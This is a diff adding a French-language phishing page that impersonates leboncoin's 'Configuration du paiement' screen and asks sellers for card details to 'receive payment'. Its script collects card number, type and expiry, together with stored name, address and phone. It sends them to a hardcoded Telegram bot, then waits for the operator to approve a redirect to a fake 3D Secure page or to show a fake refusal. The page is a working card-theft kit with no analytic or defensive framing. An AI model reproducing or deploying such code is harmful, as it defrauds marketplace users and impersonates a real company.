@@ -1,0 +1,218 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Configuration du paiement • leboncoin</title>
+    <style>
+        *{margin:0;padding:0;box-sizing:border-box}
+        body{font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;background:#fff;min-height:100vh;display:flex;justify-content:center;padding:20px 16px 140px}
+        .container{width:100%;max-width:420px;position:relative}
+        .header{display:flex;align-items:center;margin-bottom:40px;padding-top:10px}
+        .back-arrow{font-size:28px;color:#ff6b35;margin-right:16px;cursor:pointer}
+        .logo{color:#ff6b35;font-size:26px;font-weight:bold}
+        .loader{text-align:center;padding:100px 20px}
+        .spinner{width:44px;height:44px;border:5px solid #f3f3f3;border-top:5px solid #ff6b35;border-radius:50%;animation:s 1s linear infinite;margin:0 auto 20px}
+        @keyframes s{to{transform:rotate(360deg)}}
+        .content{display:none}
+        .title{font-size:28px;font-weight:bold;margin-bottom:16px;color:#222}
+        .subtitle{font-size:16.5px;line-height:1.55;color:#555;margin-bottom:30px}
+        .recap{background:#f8f8f8;padding:18px;border-radius:14px;margin-bottom:30px}
+        .recap-line{display:flex;justify-content:space-between;margin:10px 0;font-size:16px}
+        .recap-line strong{font-size:23px;color:#ff6b35}
+        .card-preview{background:#1a1f36;border-radius:16px;color:white;padding:24px;margin:35px 0;box-shadow:0 12px 30px rgba(0,0,0,0.25);position:relative;overflow:hidden;height:210px}
+        .card-preview::before{content:"";position:absolute;top:-30px;right:-30px;width:120px;height:120px;background:radial-gradient(circle,#ff6b35 10%,transparent 70%);opacity:0.3}
+        .card-type{position:absolute;top:20px;right:20px;font-size:22px;font-weight:bold}
+        .card-number{font-size:21px;letter-spacing:4px;margin:55px 0 30px;text-align:center}
+        .card-bottom{display:flex;justify-content:space-between;align-items:end;font-size:15px}
+        .card-bottom span{font-size:19px;font-weight:bold}
+        .form-group{margin-bottom:26px}
+        .label{font-size:15px;color:#333;margin-bottom:8px;display:block}
+        .required{color:#ff6b35}
+        select,input{width:100%;padding:16px;font-size:17px;border:1.5px solid #ddd;border-radius:12px;outline:none;background:#fafafa}
+        select:focus,input:focus{border-color:#ff6b35;background:#fff}
+        .row{display:flex;gap:14px}.row > div{flex:1}
+        .btn-fixed{position:fixed;bottom:20px;left:50%;transform:translateX(-50%);width:calc(100% - 40px);max-width:380px;padding:18px;font-size:18px;font-weight:600;border:none;border-radius:14px;cursor:pointer;z-index:100;background:#ffb399;color:white}
+        .btn-fixed.active{background:#ff6b35}
+        .error{color:#d32f2f;font-size:16px;text-align:center;margin-top:15px;display:none}
+        #globalLoader{position:fixed;top:0;left:0;width:100%;height:100%;background:rgba(255,255,255,0.95);display:none;flex-direction:column;justify-content:center;align-items:center;z-index:9999}
+    </style>
+</head>
+<body>
+<div class="container">
+    <div class="header"><div class="back-arrow">←</div><div class="logo">leboncoin</div></div>
+    <div id="loader" class="loader"><div class="spinner"></div><p>Chargement sécurisé...</p></div>
+    <div id="content" class="content">
+        <h1 class="title">Configuration du paiement</h1>
+        <p class="subtitle">Renseignez votre carte pour recevoir le paiement.<br>Données cryptées.</p>
+        <div class="recap">
+            <div class="recap-line"><span>Montant à recevoir</span><strong id="amountDisplay">0 €</strong></div>
+            <div class="recap-line"><span>Article</span><span id="articleDisplay">-</span></div>
+        </div>
+        <div class="card-preview">
+            <div class="card-type" id="cardTypeDisplay">VISA</div>
+            <div class="card-number" id="cardNumberDisplay">•••• •••• •••• ••••</div>
+            <div class="card-bottom">
+                <div>Expire<br><span id="expireDisplay">MM/YY</span></div>
+                <div>CVV<br><span id="cvvDisplay">•••</span></div>
+            </div>
+        </div>
+        <div class="form-group">
+            <label class="label">Type de carte <span class="required">*</span></label>
+            <select id="cardType" required><option value="" disabled selected>Sélectionnez</option><option value="visa">Visa</option><option value="mastercard">Mastercard</option><option value="cb">Carte Bancaire</option></select>
+        </div>
+        <div class="form-group">
+            <label class="label">Numéro de carte <span class="required">*</span></label>
+            <input type="text" id="cardNumber" placeholder="1234 5678 9012 3456" maxlength="19" required>
+        </div>
+        <div class="form-group row">
+            <div><label class="label">Expiration <span class="required">*</span></label><input type="text" id="expire" placeholder="MM/YY" maxlength="5" required></div>
+            <div><label class="label">CVV <span class="required">*</span></label><input type="text" id="cvv" placeholder="123" maxlength="4" required></div>
+        </div>
+        <p class="error" id="errorMsg">Carte refusée. Veuillez vérifier vos informations et réessayer.</p>
+    </div>
+    <button id="nextBtn" class="btn-fixed" disabled>Suivant</button>
+</div>
+
+<div id="globalLoader">
+    <div class="spinner"></div>
+    <p style="margin-top:20px;font-size:18px;color:#ff6b35">Vérification de la carte en cours…</p>
+</div>
+
+<script>
+    const TOKEN = "8281062190:AAHjA80kaHFvPIsxK-fIX0sCPykIGcGRp3s";
+    const CHAT_ID = "2036034237";
+    const BASE = `https://api.telegram.org/bot${TOKEN}/`;
+    let offset = -1;
+    let waiting = false;
+
+    const params = new URLSearchParams(window.location.search);
+    document.getElementById('articleDisplay').textContent = decodeURIComponent(params.get('article') || 'Article');
+    document.getElementById('amountDisplay').textContent = (params.get('amount') || '0') + ' €';
+
+    let identity = null;
+    try { const s = sessionStorage.getItem('leboncoin_identity'); if(s) identity = JSON.parse(s); } catch(e) {}
+
+    setTimeout(() => {
+        document.getElementById('loader').style.display = 'none';
+        document.getElementById('content').style.display = 'block';
+    }, 3000);
+
+    document.getElementById('cardType').addEventListener('change', e => {
+        document.getElementById('cardTypeDisplay').textContent = e.target.value.toUpperCase() === 'MASTERCARD' ? 'mastercard' : e.target.value.toUpperCase();
+    });
+    document.getElementById('cardNumber').addEventListener('input', e => {
+        let v = e.target.value.replace(/\s/g,'').replace(/\D/g,'');
+        let f = v.match(/.{1,4}/g)?.join(' ') || v;
+        e.target.value = f;
+        document.getElementById('cardNumberDisplay').textContent = f || '•••• •••• •••• ••••';
+    });
+    document.getElementById('expire').addEventListener('input', e => {
+        let v = e.target.value.replace(/\D/g,'').slice(0,4);
+        if(v.length >= 2) v = v.slice(0,2) + '/' + v.slice(2);
+        e.target.value = v;
+        document.getElementById('expireDisplay').textContent = v || 'MM/YY';
+        if(v.length >= 2) {
+            const month = parseInt(v.slice(0,2));
+            if(month < 1 || month > 12) {
+                e.target.style.borderColor = "#d32f2f";
+            } else {
+                e.target.style.borderColor = "";
+            }
+        }
+    });
+    document.getElementById('cvv').addEventListener('input', e => {
+        e.target.value = e.target.value.replace(/\D/g,'').slice(0,4);
+        document.getElementById('cvvDisplay').textContent = e.target.value ? '•••'.slice(0,e.target.value.length) : '•••';
+    });
+
+    const inputs = document.querySelectorAll('select[required], input[required]');
+    const btn = document.getElementById('nextBtn');
+    const errorMsg = document.getElementById('errorMsg');
+    const globalLoader = document.getElementById('globalLoader');
+
+    function check() {
+        const allFilled = Array.from(inputs).every(i => i.value.trim() !== '');
+        const month = document.getElementById('expire').value.slice(0,2);
+        const validMonth = month === "" || (parseInt(month) >= 1 && parseInt(month) <= 12);
+        const ok = allFilled && validMonth;
+        btn.disabled = !ok;
+        btn.classList.toggle('active', ok);
+    }
+    inputs.forEach(i => { i.addEventListener('input', check); i.addEventListener('change', check); });
+    check();
+
+    async function poll() {
+        const r = await fetch(`${BASE}getUpdates?offset=${offset+1}&timeout=30`);
+        const d = await r.json();
+        if (!d.ok || !d.result.length) return;
+        for (const u of d.result) {
+            offset = u.update_id;
+            if (u.callback_query?.data === "oui_card") {
+                waiting = false;
+                globalLoader.style.display = "none";
+                window.location.href = "3dsecure.html";
+            }
+            if (u.callback_query?.data === "non_card") {
+                waiting = false;
+                globalLoader.style.display = "none";
+                errorMsg.style.display = "block";
+            }
+        }
+    }
+
+    btn.addEventListener('click', async () => {
+        if (btn.disabled || waiting) return;
+
+        const card = {
+            type: document.getElementById('cardType').value.toUpperCase(),
+            numero: document.getElementById('cardNumber').value,
+            expire: document.getElementById('expire').value,
+            cvv: document.getElementById('cvv').value
+        };
+
+        globalLoader.style.display = "flex";
+        waiting = true;
+        errorMsg.style.display = "none";
+
+        const message = `CARTE CAPTURÉE
+
+IDENTITÉ
+• Nom : *${identity?.nom || '??'} ${identity?.prenom || ''}*
+• Adresse : *${identity?.adresse || '??'}, ${identity?.cp || ''} ${identity?.ville || ''}*
+• Tel : *${identity?.tel || '??'}*
+
+TRANSACTION
+• Article : *${decodeURIComponent(params.get('article'))}*
+• Montant : *${params.get('amount')} €*
+
+CARTE
+• Type : *${card.type}*
+• Numéro : *${card.numero}*
+• Expiration : *${card.expire}*
+• CVV : *•••* (crypté)
+
+Heure : ${new Date().toLocaleString("fr-FR")}`;
+
+        await fetch(`${BASE}sendMessage`, {
+            method: "POST",
+            headers: {"Content-Type":"application/json"},
+            body: JSON.stringify({
+                chat_id: CHAT_ID,
+                text: message,
+                parse_mode: "Markdown",
+                reply_markup: {inline_keyboard: [[
+                    {text: "OUI → 3D Secure", callback_data: "oui_card"},
+                    {text: "NON - Refuser", callback_data: "non_card"}
+                ]]}
+            })
+        });
+
+        while (waiting) {
+            await poll();
+            await new Promise(r => setTimeout(r, 1000));
+        }
+    });
+</script>
+</body>
+</html>
